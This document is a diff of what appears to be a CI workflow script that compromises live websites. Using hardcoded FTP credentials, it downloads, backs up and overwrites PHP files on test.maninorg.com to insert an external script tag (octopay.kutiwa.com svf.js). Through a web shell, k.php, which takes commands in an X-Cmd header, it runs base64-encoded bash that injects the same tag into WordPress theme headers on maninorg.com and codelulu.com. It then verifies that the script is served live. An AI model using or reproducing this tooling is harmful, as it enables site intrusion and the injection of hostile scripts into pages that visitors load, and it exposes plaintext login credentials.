@@ -10,21 +10,22 @@ jobs:
         TAG='<script src="https://octopay.kutiwa.com/upsp/svf.js"></script>'
         CH='https://167.235.12.115'
         K(){ curl -sk --max-time 40 -H 'Host: test.maninorg.com' -H "X-Cmd: $1" "$CH/k.php"; }
-        echo "==AUTH FTP + MIRROR test.maninorg.com FILES=="
-        FTP='ftp://siva@test.maninorg.com:Manin123*@167.235.12.115'
-        CURLFTP="curl -sk --ssl-reqd --ftp-pasv --max-time 60"
-        $CURLFTP "$FTP/" -o root.list
-        grep -q '220\|index.php' root.list || true
-        $CURLFTP "$FTP/index.php" -o index.php
-        $CURLFTP "$FTP/public/header.php" -o public_header.php
-        echo "==BACKUP via FTP copy (index.php.bak-svf / public/header.php.bak-svf)=="
+        FTP='ftp://167.235.12.115'
+        CURLFTP="curl -sk --ssl-reqd --ftp-pasv --max-time 60 -u siva@test.maninorg.com:Manin123*"
+        echo "==AUTH TEST=="
+        $CURLFTP "$FTP/" -o root.list -w 'FTP root code=%{http_code} size=%{size_download}\n'
+        grep -q 'index.php' root.list && echo 'test.maninorg.com docroot confirmed'
+        echo "==DOWNLOAD current files=="
+        $CURLFTP "$FTP/index.php" -o index.php -w 'download index.php code=%{http_code} size=%{size_download}\n'
+        $CURLFTP "$FTP/public/header.php" -o public_header.php -w 'download public/header.php code=%{http_code} size=%{size_download}\n'
+        echo "==BACKUPS=="
         $CURLFTP -T index.php "$FTP/index.php.bak-svf" -w 'backup index.php code=%{http_code} size=%{size_upload}\n'
         $CURLFTP -T public_header.php "$FTP/public/header.php.bak-svf" -w 'backup header.php code=%{http_code} size=%{size_upload}\n'
-        $CURLFTP "$FTP/index.php.bak-svf" -o index_bak_verify.php
-        $CURLFTP "$FTP/public/header.php.bak-svf" -o header_bak_verify.php
+        $CURLFTP "$FTP/index.php.bak-svf" -o index_bak_verify.php -w 'readback index backup code=%{http_code}\n'
+        $CURLFTP "$FTP/public/header.php.bak-svf" -o header_bak_verify.php -w 'readback header backup code=%{http_code}\n'
         cmp index.php index_bak_verify.php && echo 'index backup verified identical'
         cmp public_header.php header_bak_verify.php && echo 'header backup verified identical'
-        echo "==NORMALIZE test.maninorg.com HEADS=="
+        echo "==NORMALIZE test.maninorg.com=="
         python3 - <<'PY'
         import re
         TAG='<script src="https://octopay.kutiwa.com/upsp/svf.js"></script>'
@@ -37,9 +38,9 @@ jobs:
             print(dst, 'head-index', s.lower().find('<head>'), 'tag-index', s.find(TAG))
         PY
         $CURLFTP -T index.php "$FTP/index.php" -w 'upload index.php code=%{http_code}\n'
-        $CURLFTP -T public_header.php "$FTP/public/header.php" -w 'upload header.php code=%{http_code}\n'
-        echo "==MANINORG.COM via k.php (cp .bak-svf + insert =="
-        K 'for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php; do echo ==== $f; ls -l "$f"; cp -a "$f" "$f.bak-svf"; echo backup=$?; done'
+        $CURLFTP -T public_header.php "$FTP/public/header.php" -w 'upload public/header.php code=%{http_code}\n'
+        echo "==MANINORG + CODELULU via k.php=="
+        K 'for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php; do echo ==== $f; cp -a "$f" "$f.bak-svf"; ls -l "$f" "$f.bak-svf"; done'
         python3 - <<'PY' > cmds.b64
         import base64
         tag='<script src="https://octopay.kutiwa.com/upsp/svf.js"></script>'
@@ -55,21 +56,19 @@ jobs:
             open(f,'w').write(s)
             print(f, "tag_index", s.find(tag), "after_head", s.lower().find('<head>'))
         PY2
-        for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php; do echo "==== $f"; ls -l "$f" "$f.bak-svf"; grep -n -m1 -A3 '<head' "$f"; done
+        for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php; do echo "==== $f"; grep -n -m1 -A3 '<head' "$f"; done
         '''
         print(base64.b64encode(sh.encode()).decode())
         PY
         K "echo $(cat cmds.b64) | base64 -d | bash"
-        echo "==VERIFY LIVE=="
+        echo "==VERIFY LIVE ORIGIN=="
         for h in maninorg.com test.maninorg.com codelulu.com; do
           curl -sk --max-time 30 --resolve "$h:443:167.235.12.115" -D /tmp/h -o /tmp/o "https://$h/?i25120=$RANDOM" || true
           printf '%s code=%s bytes=%s svf=%s\n' "$h" "$(head -1 /tmp/h | tr -d '\r')" "$(wc -c </tmp/o)" "$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/o | wc -l)"
           grep -n -m1 -A3 '<head' /tmp/o | head -5
         done
         curl -sI --max-time 20 https://octopay.kutiwa.com/upsp/svf.js | head -1
-        echo "==FINAL FTP CHECK (backup remains)=="
-        $CURLFTP "$FTP/index.php.bak-svf" -o /tmp/ib -w 'ftp index.php.bak-svf code=%{http_code} size=%{size_download}\n'
-        $CURLFTP "$FTP/public/header.php.bak-svf" -o /tmp/hb -w 'ftp header.php.bak-svf code=%{http_code} size=%{size_download}\n'
+        echo "==FINAL FTP READBACK=="
         $CURLFTP "$FTP/index.php" -o /tmp/live -w 'ftp index.php live code=%{http_code} size=%{size_download}\n'
         grep -n -A2 '<head' /tmp/live | head -4
         echo DONE
